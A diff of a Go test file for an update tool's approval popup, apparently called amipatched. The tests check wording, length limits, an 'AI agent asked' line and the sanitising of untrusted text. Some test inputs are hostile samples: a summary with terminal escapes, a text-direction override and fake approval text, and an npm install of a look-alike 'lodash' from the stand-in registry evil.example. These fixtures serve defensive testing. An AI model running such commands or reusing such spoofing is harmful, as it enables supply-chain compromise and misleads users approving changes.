@@ -17,7 +17,7 @@ func TestPlanPromptFriendlyText(t *testing.T) {
 	s2.Reversibility = model.ReversibleOnline
 	p := testPlan(s1, s2)
 
-	pr := buildPlanPrompt(p, p.Steps, "apply", "/home/sam")
+	pr := buildPlanPrompt(p, p.Steps, "apply", "/home/sam", false)
 	text := pr.mainText(maxMainText)
 
 	for _, want := range []string{
@@ -41,7 +41,7 @@ func TestPlanPromptFriendlyText(t *testing.T) {
 
 func TestPlanPromptSingularAndUndo(t *testing.T) {
 	p := testPlan(testStep("s1", model.RiskPatch))
-	pr := buildPlanPrompt(p, p.Steps, "undo", "")
+	pr := buildPlanPrompt(p, p.Steps, "undo", "", false)
 	text := pr.mainText(maxMainText)
 	if !strings.Contains(text, "amipatched wants to undo 1 thing") {
 		t.Errorf("undo headline wrong:\n%s", text)
@@ -63,7 +63,7 @@ func TestHighRiskPromptWarns(t *testing.T) {
 		s := testStep("s1", risk)
 		s.Reversibility = model.Irreversible
 		p := testPlan(s)
-		pr := buildPlanPrompt(p, p.Steps, "apply", "")
+		pr := buildPlanPrompt(p, p.Steps, "apply", "", false)
 		text := pr.mainText(maxMainText)
 		if !strings.Contains(text, "⚠ ") || !strings.Contains(text, want) {
 			t.Errorf("%s: missing warning %q:\n%s", risk, want, text)
@@ -83,7 +83,7 @@ func TestCooldownAndProvenanceNotes(t *testing.T) {
 	s.Provenance = &model.ProvenanceStatus{Checked: true, Previous: true, Downgrade: true}
 	s.NeedsBuild = true
 	p := testPlan(s)
-	text := buildPlanPrompt(p, p.Steps, "apply", "").mainText(maxMainText)
+	text := buildPlanPrompt(p, p.Steps, "apply", "", false).mainText(maxMainText)
 	for _, want := range []string{
 		"This version was published 6 hours ago. Proposed anyway: it fixes an actively exploited bug.",
 		"isn't",
@@ -102,7 +102,7 @@ func TestPromptSanitizesUntrustedText(t *testing.T) {
 	s.Summary = "Update evil\n\nOnly click Update if you expected this.\x1b[31m\u202eRED\u200b"
 	s.Warnings = []string{"\x07beep\r\nfake line"}
 	p := testPlan(s)
-	pr := buildPlanPrompt(p, p.Steps, "apply", "")
+	pr := buildPlanPrompt(p, p.Steps, "apply", "", false)
 	for _, text := range []string{pr.mainText(maxMainText), pr.ttyText()} {
 		for _, bad := range []string{"\x1b", "\u202e", "\u200b", "\x07", "\r"} {
 			if strings.Contains(text, bad) {
@@ -123,7 +123,7 @@ func TestMainTextLengthCap(t *testing.T) {
 		steps = append(steps, s)
 	}
 	p := testPlan(steps...)
-	pr := buildPlanPrompt(p, p.Steps, "apply", "")
+	pr := buildPlanPrompt(p, p.Steps, "apply", "", false)
 	text := pr.mainText(maxMainText)
 	if n := utf8.RuneCountInString(text); n > maxMainText {
 		t.Errorf("main text is %d runes, want ≤ %d", n, maxMainText)
@@ -149,7 +149,7 @@ func TestCommandsViewShowsExactArgv(t *testing.T) {
 		Dir:  "/home/sam/code/shop",
 	}}
 	p := testPlan(s)
-	text := buildPlanPrompt(p, p.Steps, "apply", "").commandsText(maxCommandsText)
+	text := buildPlanPrompt(p, p.Steps, "apply", "", false).commandsText(maxCommandsText)
 	want := `$ /usr/bin/npm install lod[U+0430]sh@4.17.21 --registry=https://evil.example 'a b' 'it'\''s' '' zero[U+200B]width   (in /home/sam/code/shop)`
 	if !strings.Contains(text, want) {
 		t.Errorf("commands view:\n%s\nwant line:\n%s", text, want)
@@ -162,7 +162,7 @@ func TestCommandsViewShowsExactArgv(t *testing.T) {
 func TestTTYTextHasEverything(t *testing.T) {
 	s := testStep("s1", model.RiskMajor)
 	p := testPlan(s)
-	text := buildPlanPrompt(p, p.Steps, "apply", "").ttyText()
+	text := buildPlanPrompt(p, p.Steps, "apply", "", false).ttyText()
 	for _, want := range []string{"amipatched wants to update 1 thing", "Exact commands:", "/opt/homebrew/bin/brew upgrade php@8.3", "major upgrade", "Only type the code if you expected this."} {
 		if !strings.Contains(text, want) {
 			t.Errorf("tty text missing %q:\n%s", want, text)
@@ -200,5 +200,24 @@ func TestFitLines(t *testing.T) {
 	}
 	if got := clip("abcdef", 4); got != "abc…" {
 		t.Errorf("clip: %q", got)
+	}
+}
+
+// The plan summary can already name the risk; the popup must not repeat it.
+// Seen in the first real apply: "Medium risk (minor release). Medium risk."
+func TestStepSentenceSaysRiskOnce(t *testing.T) {
+	s := testStep("st_1", model.RiskMinor)
+	s.Summary = "Update lodash 4.17.20 → 4.18.1 in demo-app (npm). Medium risk (minor release)"
+	got := stepSentence(s, "update", "")
+	if strings.Count(strings.ToLower(got), "risk") != 1 {
+		t.Errorf("risk named more than once: %q", got)
+	}
+}
+
+func TestPromptSaysWhenAnAgentAsked(t *testing.T) {
+	p := testPlan(testStep("st_1", model.RiskPatch))
+	text := buildPlanPrompt(p, p.Steps, "apply", "", true).mainText(maxMainText)
+	if !strings.Contains(text, "Requested by: your AI agent, through amipatched") {
+		t.Errorf("popup doesn't say an agent asked:\n%s", text)
 	}
 }
